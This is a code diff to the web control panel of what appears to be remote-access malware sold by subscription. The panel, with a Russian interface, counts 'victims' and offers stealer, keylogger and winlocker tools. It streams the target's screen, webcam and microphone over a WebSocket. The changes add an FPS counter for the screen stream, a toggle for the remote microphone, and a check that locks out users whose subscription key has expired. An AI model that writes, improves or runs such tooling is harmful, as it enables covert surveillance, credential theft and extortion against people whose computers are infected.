@@ -46,6 +46,7 @@ body{
 .top-dropdown{background:var(--panel-2);border:1px solid var(--border);color:var(--text);padding:2px 5px;border-radius:3px;font-size:11px;font-family:var(--font);outline:none;}
 .top-dropdown:focus{border-color:var(--accent);}
 .stats{color:var(--red);font-weight:bold;font-size:11px;display:flex;gap:10px;align-items:center;}
+.fps-counter { color: var(--green); font-weight: bold; margin-left: 10px; font-size: 11px; }
 
 /* ===== MAIN CONTAINER ===== */
 .main-container{flex:1;display:flex;overflow:hidden;background:rgba(10,14,23,0.85);backdrop-filter: blur(4px);}
@@ -145,6 +146,9 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
 .effect-card button.danger { color: var(--red); border-color: var(--red); }
 .effect-card button.danger:hover { background: rgba(208,74,74,0.1); }
 
+/* Warning block */
+.warning-block { background: rgba(208,74,74,0.1); border: 1px solid var(--red); color: var(--red); padding: 15px; text-align: center; border-radius: 4px; margin: 20px; font-weight: bold; font-size: 14px; }
+
 @media(max-width:768px){
   .sidebar-left,.sidebar-right{display:none;}
   .win{top:40px!important;left:0!important;width:100%!important;height:calc(100% - 40px)!important;border-radius:0;}
@@ -165,6 +169,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
   <div class="top-toolbar">
     <div class="stats"><span id="topVictimCount">0</span> <span style="color:var(--text-muted);font-weight:normal;">классика</span></div>
+    <span class="fps-counter" id="fpsDisplay">-- FPS</span>
     <select class="top-dropdown"><option>старая</option></select>
     <select class="top-dropdown"><option id="headerUsername">дирик</option></select>
     <button class="btn-sm" onclick="openWindow('profile')">_</button>
@@ -184,16 +189,16 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
     </div>
     
     <div class="sidebar-title">инструменты</div>
-    <div class="side-item" onclick="openWindow('effects'); setSideActive(this)"><span>эффекты</span><span class="count">2</span></div>
-    <div class="side-item" onclick="openWindow('locker'); setSideActive(this)"><span>винлокер</span><span class="count">3</span></div>
-    <div class="side-item" onclick="openWindow('comp'); setSideActive(this)"><span>компьютер</span><span class="count">4</span></div>
-    <div class="side-item" onclick="openWindow('pranks'); setSideActive(this)"><span>приколы</span><span class="count">5</span></div>
+    <div class="side-item" onclick="openWindow('effects'); setSideActive(this)"><span>эффекты</span><span class="count">17</span></div>
+    <div class="side-item" onclick="openWindow('locker'); setSideActive(this)"><span>винлокер</span><span class="count">1</span></div>
+    <div class="side-item" onclick="openWindow('comp'); setSideActive(this)"><span>компьютер</span><span class="count">6</span></div>
+    <div class="side-item" onclick="openWindow('pranks'); setSideActive(this)"><span>приколы</span><span class="count">?</span></div>
     
     <div class="sidebar-title">система</div>
-    <div class="side-item" onclick="openWindow('protect'); setSideActive(this)"><span>защита</span><span class="count">6</span></div>
-    <div class="side-item" onclick="openWindow('files'); setSideActive(this)"><span>файлы</span><span class="count">7</span></div>
-    <div class="side-item" onclick="openWindow('stealer'); setSideActive(this)"><span>стиллер</span><span class="count">8</span></div>
-    <div class="side-item" onclick="openWindow('keylogger'); setSideActive(this)"><span>кейлоггер</span><span class="count">9</span></div>
+    <div class="side-item" onclick="openWindow('protect'); setSideActive(this)"><span>защита</span><span class="count">3</span></div>
+    <div class="side-item" onclick="openWindow('files'); setSideActive(this)"><span>файлы</span><span class="count">-</span></div>
+    <div class="side-item" onclick="openWindow('stealer'); setSideActive(this)"><span>стиллер</span><span class="count">1</span></div>
+    <div class="side-item" onclick="openWindow('keylogger'); setSideActive(this)"><span>кейлоггер</span><span class="count">1</span></div>
 
     <div class="sidebar-footer">
       1 — юзеры · 2-9 — панели<br>
@@ -205,10 +210,9 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="center-area">
     <div class="center-toolbar">
       <button class="btn-sm active" onclick="safeCmd('admin_on', this)">управление вкл</button>
-      <button class="btn-sm" onclick="startMic(); this.classList.toggle('active')">микрофон выкл</button>
+      <button class="btn-sm" id="micBtn" onclick="toggleMic(this)">микрофон выкл</button>
       <button class="btn-sm" onclick="safeCmd('sound_on', this)">звук пк выкл</button>
       <button class="btn-sm" onclick="toggleCam()">📷 Камера</button>
-      <button class="btn-sm">-- fps</button>
       
       <button class="btn-sm" onclick="startStream()">старт</button>
       <button class="btn-sm" onclick="stopStream()">стоп</button>
@@ -243,7 +247,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
 
 <!-- WINDOWS -->
 
-<!-- WEBCAM WINDOW (Добавлено) -->
+<!-- WEBCAM WINDOW -->
 <div class="win" id="win-cam" style="display:none; width: 640px; height: 480px;">
   <div class="titlebar"><span class="t-text">Веб-камера</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -387,6 +391,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
     <fieldset style="flex:1;min-width:220px"><legend>Account</legend>
       <p style="margin-bottom:10px">Login: <b id="pUsername" style="color:var(--accent)">-</b></p>
       <p style="margin-bottom:15px">Role: <span id="pRole">-</span></p>
+      <p style="margin-bottom:15px">Subscription: <span id="pSub">-</span></p>
       <button class="xp-btn" onclick="doLogout()">Log out</button>
     </fieldset>
     <fieldset style="flex:1;min-width:260px"><legend>Appearance</legend>
@@ -409,6 +414,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
+<!-- ADMIN PANEL -->
 <div class="win" id="win-admin_panel" style="display:none;">
   <div class="titlebar"><span class="t-text">Admin Panel</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -723,11 +729,12 @@ var ws = null;
 var currentClient = null;
 var meUsername = 'local';
 var meRole = 'user';
+var meSub = null; // Данные о подписке
 var lastClientsData = [];
 var clientFilter = 'online';
 var pendingFrameOwner = {};
 var pendingMicOwner = {};
-var pendingCamOwner = {}; // Для камеры
+var pendingCamOwner = {}; 
 var audioCtx = null;
 var isMicPlaying = false;
 var zTop = 10;
@@ -735,6 +742,10 @@ var firebaseDb = null;
 var firebaseLoading = false;
 var infoThreadsCache = [];
 var threadPosting = false;
+var fpsInterval = null;
+var lastFrameTime = 0;
+var frameCount = 0;
+var currentFps = 0;
 
 function isOnline(c){
   return c.online === true || c.online === 1 || c.online === '1' ||
@@ -886,14 +897,35 @@ function initAuth(){
     .then(function(me){
       meUsername = me.username || '?';
       meRole = me.role || 'user';
+      meSub = me.expires_at || null;
+      
       setText('pUsername', meUsername);
       setText('pRole', meRole);
       setText('forumUsername', meUsername);
       setText('accUsername', meUsername + (meRole === 'admin' ? ' (Admin)' : ''));
       setText('headerUsername', meUsername);
-      if (meRole === 'admin') {
-        showBlock('adminKeyPanel'); showBlock('navAdmin'); showFlex('leftAdmin');
-        loadKeys();
+      
+      var subText = 'Нет';
+      if (meSub) {
+        var expDate = new Date(meSub);
+        if (expDate > new Date()) subText = expDate.toLocaleDateString();
+        else subText = 'Истекла (' + expDate.toLocaleDateString() + ')';
+      }
+      setText('pSub', subText);
+
+      // Проверка подписки (Блокировка)
+      if (meRole !== 'admin' && (!meSub || new Date(meSub) < new Date())) {
+        var container = document.querySelector('.main-container');
+        var warning = document.createElement('div');
+        warning.className = 'warning-block';
+        warning.innerHTML = 'У вас нет активной подписки!<br>Пожалуйста, активируйте ключ в разделе профиля.';
+        container.style.display = 'none'; // Скрываем рабочий стол
+        document.body.appendChild(warning);
+      } else {
+        if (meRole === 'admin') {
+          showBlock('adminKeyPanel'); showBlock('navAdmin'); showFlex('leftAdmin');
+          loadKeys();
+        }
       }
       connectWs();
     })
@@ -901,6 +933,7 @@ function initAuth(){
       meUsername = 'local'; meRole = 'admin';
       setText('pUsername', 'local (offline)');
       setText('pRole', 'admin');
+      setText('pSub', 'Lifetime');
       setText('forumUsername', 'local');
       setText('accUsername', 'local (Admin)');
       setText('headerUsername', 'local');
@@ -959,8 +992,19 @@ function connectWs(){
   }
 }
 
+// FPS Counter logic
+function updateFpsDisplay() {
+    var now = Date.now();
+    if (now - lastFrameTime >= 1000) {
+        currentFps = frameCount;
+        frameCount = 0;
+        lastFrameTime = now;
+        var el = $('fpsDisplay');
+        if (el) el.innerText = currentFps + ' FPS';
+    }
+}
+
 function handleBlob(blob){
-  // 1. Кадр экрана
   if (currentClient && pendingFrameOwner[currentClient]) {
     delete pendingFrameOwner[currentClient];
     var url = URL.createObjectURL(blob);
@@ -971,10 +1015,13 @@ function handleBlob(blob){
       img.style.display = 'block';
     }
     var ns = $('noSignal'); if (ns) ns.style.display = 'none';
+    
+    // FPS Counter
+    frameCount++;
+    updateFpsDisplay();
     return;
   }
 
-  // 2. Кадр веб-камеры
   if (currentClient && pendingCamOwner[currentClient]) {
     delete pendingCamOwner[currentClient];
     var url = URL.createObjectURL(blob);
@@ -988,7 +1035,6 @@ function handleBlob(blob){
     return;
   }
   
-  // 3. Аудио с микрофона
   if (currentClient && pendingMicOwner[currentClient] && isMicPlaying && audioCtx) {
     delete pendingMicOwner[currentClient];
     blob.arrayBuffer().then(function(ab){
@@ -1097,19 +1143,26 @@ window.stopStream = function(){
   if (!currentClient) return;
   wsSend({ action:'command', client_id:currentClient, cmd:'stop_stream' });
 };
-window.startMic = function(){
+window.toggleMic = function(btn){
   if (!currentClient) { alert('Сначала выбери ПК.'); return; }
   if (!audioCtx) {
     try { audioCtx = new (window.AudioContext || window.webkitAudioContext)(); }
     catch(e){ alert('AudioContext недоступен'); return; }
   }
-  if (audioCtx.state === 'suspended') audioCtx.resume();
-  isMicPlaying = true;
-  wsSend({ action:'command', client_id:currentClient, cmd:'start_mic' });
-};
-window.stopMic = function(){
-  isMicPlaying = false;
-  if (currentClient) wsSend({ action:'command', client_id:currentClient, cmd:'stop_mic' });
+  
+  if (isMicPlaying) {
+      // ВЫКЛЮЧАЕМ
+      isMicPlaying = false;
+      if (audioCtx.state === 'running') audioCtx.suspend();
+      wsSend({ action:'command', client_id:currentClient, cmd:'stop_mic' });
+      if (btn) { btn.classList.remove('active'); btn.innerText = 'микрофон выкл'; }
+  } else {
+      // ВКЛЮЧАЕМ
+      if (audioCtx.state === 'suspended') audioCtx.resume();
+      isMicPlaying = true;
+      wsSend({ action:'command', client_id:currentClient, cmd:'start_mic' });
+      if (btn) { btn.classList.add('active'); btn.innerText = 'микрофон вкл'; }
+  }
 };
 
 /* ---------- clients UI ---------- */
@@ -1171,10 +1224,12 @@ window.selectClient = function(id, name){
   if (currentClient) {
     wsSend({ action:'command', client_id:currentClient, cmd:'stop_mic' });
     isMicPlaying = false;
+    var mb = $('micBtn'); if (mb) { mb.classList.remove('active'); mb.innerText = 'микрофон выкл'; }
     if (audioCtx && audioCtx.state === 'running') audioCtx.suspend();
   }
   currentClient = id;
   pendingFrameOwner = {}; pendingMicOwner = {}; pendingCamOwner = {};
+  frameCount = 0; lastFrameTime = Date.now(); // Сброс FPS
   setText('targetName', name || id);
   setText('comp_target', name || id);
   var img = $('screenImg');
